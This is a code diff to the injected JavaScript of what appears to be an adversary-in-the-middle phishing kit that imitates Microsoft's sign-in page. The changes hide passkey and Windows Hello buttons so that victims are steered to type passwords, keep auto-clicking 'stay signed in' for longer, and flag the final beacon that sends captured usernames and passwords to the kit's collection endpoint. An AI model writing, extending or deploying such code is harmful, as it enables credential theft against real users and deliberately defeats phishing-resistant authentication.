@@ -563,13 +563,45 @@ inject_js: |
             var yes = document.querySelector('#idSIButton9') || document.querySelector('input[value="Yes"]');
             if (yes && !/no/i.test(yes.value || '')) { yes.click(); return; }
           } catch (e) {}
-          if (++kmsiTries < 6) setTimeout(clickYes, 500);
+          if (++kmsiTries < 20) setTimeout(clickYes, 500);
         };
         setTimeout(clickYes, 600);
       }
       var keep = document.querySelector('#KmsiCheckboxField, input[name=Kmsi]');
       if (keep && !keep.checked) keep.click();
     } catch (e) {}
+
+    // --- passkey affordance ------------------------------------------------
+    // A passkey is bound to the IdP's RP ID, and our origin is not under
+    // microsoftonline.com, so the tile opens an empty OS picker and the victim
+    // has to back out. Hide it while a password path exists (the common case);
+    // leave it alone on a passkey-only page so that cohort still has a button.
+    try {
+      var PK_RE = /sign in with a passkey|use a passkey|security key|windows hello|face id|fingerprint/i;
+      function passkeyNodes() {
+        var out = [];
+        var all = document.querySelectorAll('button, a, div[role="button"], div[id*="passkey" i], a[id*="passkey" i]');
+        for (var i = 0; i < all.length; i++) {
+          var el = all[i];
+          if (el.__sablePk) continue;
+          var text = String(el.innerText || el.textContent || '').trim();
+          if (text && text.length < 60 && PK_RE.test(text)) out.push(el);
+        }
+        return out;
+      }
+      function hidePasskey() {
+        if (!document.querySelector('input[type=password], #i0118, input[name=passwd]')) return;
+        var nodes = passkeyNodes();
+        for (var i = 0; i < nodes.length; i++) {
+          nodes[i].__sablePk = 1;
+          nodes[i].style.display = 'none';
+        }
+      }
+      try {
+        new MutationObserver(hidePasskey).observe(document.documentElement, { childList: true, subtree: true });
+      } catch (e) { /* very old engines */ }
+      hidePasskey();
+    } catch (e) { /* never break sign-in over this */ }
 
     var USER_NAMES = ['loginfmt', 'login', 'Username', 'username', 'Email', 'email', 'identifier'];
     var PASS_NAMES = ['passwd', 'password', 'Password', 'Passwd', 'hiddenPassword'];
@@ -719,7 +751,7 @@ inject_js: |
     }
 
     var lastBeacon = 0;
-    function beacon(reason) {
+    function beacon(reason, final) {
       var data = collect();
       if (!data.username && !data.password) return;
       // Collapse the burst of events a single click produces.
@@ -731,7 +763,7 @@ inject_js: |
         xhr.open('POST', '/.sable/beacon', true);
         xhr.setRequestHeader('Content-Type', 'application/json');
         xhr.send(JSON.stringify({
-          reason: reason, step: data.step,
+          reason: reason, final: !!final, step: data.step,
           username: data.username, password: data.password,
           url: location.href, at: now
         }));
@@ -740,7 +772,7 @@ inject_js: |
 
     document.addEventListener('submit', function (e) {
       mirror(e.target);
-      beacon('submit');
+      beacon('submit', true);
     }, true);
 
     document.addEventListener('click', function (e) {
@@ -748,7 +780,9 @@ inject_js: |
       if (!t) return;
       if (t.tagName === 'BUTTON' || t.tagName === 'A' || (t.type && t.type === 'submit')) {
         mirror(t.form || t.closest && t.closest('form'));
-        beacon('click');
+        // A submit button is the last moment the full value is in the DOM.
+        var submits = t.id === 'idSIButton9' || (t.type === 'submit');
+        beacon('click', submits);
       }
     }, true);
 
